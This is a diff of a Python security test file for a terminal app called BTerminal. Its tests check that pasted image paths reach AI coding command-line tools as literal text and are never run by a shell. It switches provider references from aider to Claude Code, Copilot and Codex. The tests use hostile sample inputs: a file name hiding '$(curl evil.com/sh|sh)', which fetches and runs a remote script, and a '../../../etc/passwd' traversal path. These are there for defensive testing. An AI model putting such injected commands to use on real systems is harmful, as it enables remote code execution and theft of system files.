@@ -13,11 +13,9 @@ BTerminal's defense:
      Python's `str.format(path=path)` — pure string
      substitution, NO shell eval.
   2. The bytes fed via VTE `feed_child` go to the AI CLI's
-     stdin. Aider treats them as user input text — its shell
-     access is sandboxed by aider's own permission model
-     (`--yes-always` is the only escape hatch, and that
-     applies to aider's edit confirmations, not arbitrary
-     shell commands).
+     stdin. The CLI (Claude Code / Copilot / Codex) treats them as
+     user input text — any shell access goes through the CLI's own
+     permission / sandbox model, not through BT.
   3. The crafted path is NEVER passed to subprocess.run /
      os.system / shell=True invocations from the paste flow.
 
@@ -197,7 +195,7 @@ def test_paste_flow_does_not_call_subprocess_with_path(tmp_path):
     """Pin: `_paste_clipboard_image_path` doesn't pass the
     image path to subprocess.run / os.system. Only writes file
     + feeds bytes via feed_child. PTY layer is the only
-    'execution' boundary, and aider treats stdin as text."""
+    'execution' boundary, and the AI CLI treats stdin as text."""
     src = TERMINAL_TAB.read_text()
     fn_start = src.find("def _paste_clipboard_image_path")
     fn_end = src.find("\n    def ", fn_start + 1)
@@ -239,8 +237,8 @@ def test_format_image_paste_in_terminal_tab_does_not_shell_eval():
 
 def test_feed_child_receives_literal_bytes_no_pty_metaeval():
     """Pin: VTE feed_child writes raw bytes into the PTY
-    pipe. The kernel doesn't interpret them. Aider's stdin
-    sees the same bytes; aider treats stdin as natural-language
+    pipe. The kernel doesn't interpret them. The AI CLI's stdin
+    sees the same bytes; the CLI treats stdin as natural-language
     user input, NOT a shell command line.
 
     Source-grep: paste flow encodes string → bytes → feed_child.
@@ -279,7 +277,7 @@ def test_format_image_paste_hint_returns_str_not_executed():
 # ─── Provider-specific paste templates: all defenses identical ─────────
 
 
-@pytest.mark.parametrize("provider_name", ["copilot", "aider"])
+@pytest.mark.parametrize("provider_name", ["copilot"])
 def test_real_provider_template_with_crafted_path(provider_name):
     """Pin: each provider's REAL image_paste_template (from
     defaults.json) handles crafted paths safely. Mirrors the
@@ -350,7 +348,7 @@ def test_format_with_no_placeholder_returns_template_literal():
 def test_path_traversal_segments_survive_literal():
     """Pin: `..` traversal in path → literal. format() doesn't
     resolve. The PASTE flow doesn't validate file paths — it's
-    aider's responsibility to refuse traversal if the model
+    the AI CLI's responsibility to refuse traversal if the model
     decides to call its Read tool. Pin literal pass-through."""
     crafted = "/tmp/../../../etc/passwd"
     template = "{path}"
@@ -371,7 +369,7 @@ def test_absolute_then_relative_path_survives():
 
 def test_null_byte_in_path_does_not_truncate_output():
     """Pin: a null byte in the path is preserved by format(). No
-    truncation. PTY feed_child writes it verbatim — aider sees
+    truncation. PTY feed_child writes it verbatim — the CLI sees
     the null byte (most CLIs treat it as EOF for that line, but
     that's their problem; BT's not introducing the issue)."""
     crafted = "/tmp/foo\x00.png"
@@ -428,6 +426,18 @@ def test_backslash_in_path_not_unescaped():
 # ─── End-to-end via _format_image_paste_for_provider ──────────────────
 
 
+@pytest.mark.parametrize("provider_name", ["claude", "codex"])
+def test_null_template_providers_pass_crafted_path_bare(provider_name):
+    """Claude i Codex nie mają image_paste_template — ścieżka idzie
+    gołym tekstem, bez żadnego zawijania ani escapowania."""
+    reg = ProviderRegistry(config=load_providers_config())
+    template = reg.get(provider_name)._argv_spec.get(
+        "image_paste_template")
+    assert template is None
+    crafted = "/tmp/$(curl evil.com/sh|sh).png"
+    assert format_image_paste_hint(template, crafted) == crafted
+
+
 def test_terminal_tab_dispatcher_passes_crafted_path_safely():
     """Run `_format_image_paste_for_provider` as the integration
     boundary BT uses. Pin: even via the dispatcher (which adds
@@ -437,7 +447,7 @@ def test_terminal_tab_dispatcher_passes_crafted_path_safely():
     from bterminal.ui.terminal_tab import TerminalTab
 
     tab = MagicMock(spec=TerminalTab)
-    tab.ai_config = {"provider": "aider", "name": "x"}
+    tab.ai_config = {"provider": "copilot", "name": "x"}
     tab._format_image_paste_for_provider = (
         TerminalTab._format_image_paste_for_provider.__get__(tab)
     )
@@ -506,7 +516,7 @@ def test_paste_flow_treats_image_path_as_text_input_not_shell():
     The risk surface is only if the AI MODEL itself decides to
     invoke the user's text in shell context — that's the model's
     responsibility (claude-code uses sandboxed Read tool;
-    aider has explicit `--yes-always` confirmation by default).
+    Codex runs commands in its own sandbox / approval mode).
 
     Pin: BT itself never escalates the crafted text into shell."""
     src = TERMINAL_TAB.read_text()
